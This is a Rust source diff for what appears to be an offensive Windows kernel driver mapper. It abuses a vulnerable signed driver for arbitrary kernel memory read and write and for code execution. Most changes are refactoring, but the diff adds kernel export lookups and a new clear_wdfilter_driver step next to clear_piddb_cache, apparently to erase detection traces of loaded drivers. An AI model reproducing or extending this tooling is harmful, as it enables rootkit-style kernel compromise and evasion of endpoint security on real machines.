@@ -6,6 +6,7 @@ pub mod cache;
 
 use std::ffi::CString;
 use std::io::Error;
+use std::ptr;
 use libloading::Library;
 use peload_rs::backend::LoaderBackend;
 use peload_rs::err::LdrError;
@@ -38,6 +39,8 @@ pub enum HookMode {
     OnFreePool,
     RtlLookupElementGenericTableAvl,
     RtlDeleteElementGenericTableAvl,
+    ExAcquireResourceExclusiveLite,
+    ExReleaseResourceLite,
 }
 
 #[derive(Clone)]
@@ -48,7 +51,6 @@ pub struct FuncHook {
 }
 
 pub struct VulnDriverMap<'a, T: DriverMap> {
-    name: String,
     driver_path: String,
     driver: &'a DeviceDriver,
     mapper: T,
@@ -58,6 +60,8 @@ pub struct VulnDriverMap<'a, T: DriverMap> {
     free_pool: VirtAddr,
     rtl_lookup_elm_table_avl: VirtAddr,
     rtl_delete_elm_avl: VirtAddr,
+    ex_acquire_resource_exclusive_lite: VirtAddr,
+    ex_release_resource_lite: VirtAddr,
     lib_hook: Library,
     cr3: Option<PhysAddr>
 }
@@ -103,39 +107,42 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         match self.cr3 {
             Some(cr3) => {
                 let phys = self.drv_virtual_to_physical(cr3, va)?;
-                self.raw_read_memory(phys.as_u64(), buf)
+                self.raw_read_memory(phys.as_u64(), buf).map_err(MapErr::ReadError)
             }
-            None => self.raw_read_memory(va.as_u64(), buf)
-        }.map_err(MapErr::ReadError)
+            None => self.raw_read_memory(va.as_u64(), buf).map_err(MapErr::ReadError)
+        }
     }
-
 
     pub fn vuln_write_memory(&mut self, va: VirtAddr, buf: &[u8]) -> Result<(), MapErr<T::E>> {
         match self.cr3 {
             Some(cr3) => {
                 let phys = self.drv_virtual_to_physical(cr3, va)?;
-                self.raw_write_memory(phys.as_u64(), buf)
+                self.raw_write_memory(phys.as_u64(), buf).map_err(MapErr::WriteError)
             }
-            None => self.raw_write_memory(va.as_u64(), buf)
-        }.map_err(MapErr::WriteError)
+            None => self.raw_write_memory(va.as_u64(), buf).map_err(MapErr::WriteError)
+        }
     }
+
     pub fn get_func_addr(&self, module: &str, module_path: &str, func_name: &str) -> Result<VirtAddr, MapErr<T::E>> {
-        let module = get_module_from_modules(module, &self.loaded).map_err(MapErr::GetModule)?;
-        let file = std::fs::read(module_path).map_err(MapErr::ReadFile)?;
-        let pe = goblin::pe::PE::parse(&file).map_err(MapErr::ParsePe)?;
-        let exported = pe.exports.iter().find(|e| e.name.map(|p| p == func_name).unwrap_or(false)).ok_or(MapErr::NotFindedExport(func_name.into()))?;
+        let module = get_module_from_modules(module, &self.loaded).map_err(MapErr::ModuleNotFound)?;
+        let file = std::fs::read(module_path).map_err(MapErr::ReadFileError)?;
+        let pe = goblin::pe::PE::parse(&file).map_err(MapErr::ParsePeError)?;
+        let exported = pe.exports.iter().find(|e| e.name.map(|p| p == func_name).unwrap_or(false)).ok_or(MapErr::ExportNotFound(func_name.into()))?;
         Ok(VirtAddr::new(exported.rva as u64 + module.img_base))
     }
 
     pub fn init(&mut self) -> Result<(), MapErr<T::E>> {
-        self.loaded = get_all_modules().map_err(MapErr::GetModule)?;
+        self.loaded = get_all_modules().map_err(MapErr::ModuleNotFound)?;
         const MODULE_NAME: &str = "ntoskrnl.exe";
         const MODULE_PATH: &str = r"C:\Windows\System32\ntoskrnl.exe";
         self.ex_alloc_pool = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExAllocatePool")?;
         self.free_pool = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExFreePool")?;
         self.rtl_lookup_elm_table_avl = self.get_func_addr(MODULE_NAME, MODULE_PATH, "RtlLookupElementGenericTableAvl")?;
         self.rtl_delete_elm_avl = self.get_func_addr(MODULE_NAME, MODULE_PATH, "RtlDeleteElementGenericTableAvl")?;
+        self.ex_acquire_resource_exclusive_lite = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExAcquireResourceExclusiveLite")?;
+        self.ex_release_resource_lite = self.get_func_addr(MODULE_NAME, MODULE_PATH, "ExReleaseResourceLite")?;
         self.clear_piddb_cache()?;
+        self.clear_wdfilter_driver()?;
         Ok(())
     }
 
@@ -146,10 +153,10 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     //     })
     // }
 
-    pub fn new(mapper: T, name: String, driver_path: String, driver: &'a DeviceDriver) -> Result<Self, MapErr<T::E>> where <T as DriverMap>::E: std::fmt::Debug {
-        let lib_hook = unsafe {Library::new(DLL_HOOK).map_err(MapErr::LoadModule)?};
+    pub fn new(mapper: T, driver_path: String, driver: &'a DeviceDriver) -> Result<Self, MapErr<T::E>> where <T as DriverMap>::E: std::fmt::Debug {
+        let lib_hook = unsafe {Library::new(DLL_HOOK).map_err(MapErr::ModuleLoadError)?};
         let mut this = Self {
-            name, driver, mapper, driver_path,
+            driver, mapper, driver_path,
             cr3: None,
             loaded: Vec::new(),
             func_hook: None,
@@ -158,12 +165,12 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             free_pool: VirtAddr::zero(),
             rtl_lookup_elm_table_avl: VirtAddr::zero(),
             rtl_delete_elm_avl: VirtAddr::zero(),
+            ex_acquire_resource_exclusive_lite: VirtAddr::zero(),
+            ex_release_resource_lite: VirtAddr::zero(),
         };
-        match T::TYPE_OF_RW {
+        match this.mapper.type_of_rw() {
             TypeOfRw::Virtual => {},
-            TypeOfRw::Physical => {
-                this.find_system_cr3_low_stub()?;
-            }
+            TypeOfRw::Physical => this.find_system_cr3_low_stub()?,
         }
         this.init()?;
        Ok(this)
@@ -219,15 +226,14 @@ impl<'a, T: DriverMap> LoaderBackend for VulnDriverMap<'a, T> {
     fn resolve_sys_path(&mut self, dll_name: &str) -> Result<String, Self::E> {
         let dll_name = CString::new(dll_name).unwrap();
         unsafe {
-            let module = LoadLibraryExA(dll_name.as_ptr() as _, std::ptr::null_mut(), DONT_RESOLVE_DLL_REFERENCES);
+            let module = LoadLibraryExA(dll_name.as_ptr() as _, ptr::null_mut(), DONT_RESOLVE_DLL_REFERENCES);
             if module.is_null() {
-                return Err(MapErr::LoadModuleRaw(Error::last_os_error()));
+                return Err(MapErr::RawModuleLoadError(Error::last_os_error()));
             }
-
             let mut buffer = vec![0u8; 260];
             let len = GetModuleFileNameA(module, buffer.as_mut_ptr(), buffer.len() as u32);
             let result = if len == 0 {
-                Err(MapErr::GetFileName(Error::last_os_error()))
+                Err(MapErr::FileNameError(Error::last_os_error()))
             } else {
                 buffer.truncate(len as usize);
                 Ok(String::from_utf8_lossy(&buffer).into_owned())
@@ -238,10 +244,14 @@ impl<'a, T: DriverMap> LoaderBackend for VulnDriverMap<'a, T> {
     }
 
     fn read_file(&mut self, path: &str) -> Result<Vec<u8>, Self::E> {
-        std::fs::read(path).map_err(MapErr::ReadFile)
+        std::fs::read(path).map_err(MapErr::ReadFileError)
     }
 
-    fn execute(&mut self, addr: u64, _arg: HashMap<MfsRegister, u64>) -> Result<i32, Self::E> {
-        self.call_custom_handler(VirtAddr::new(addr))
+    fn execute(&mut self, addr: u64, arg: HashMap<MfsRegister, u64>) -> Result<i32, Self::E> {
+        let rcx = arg.get(&MfsRegister::Rcx).cloned().unwrap_or_default();
+        let rdx = arg.get(&MfsRegister::Rdx).cloned().unwrap_or_default();
+        let r8 = arg.get(&MfsRegister::R8).cloned().unwrap_or_default();
+        let r9 = arg.get(&MfsRegister::R9).cloned().unwrap_or_default();
+        self.call_custom_handler(VirtAddr::new(addr), rcx, rdx, r8, r9)
     }
 }
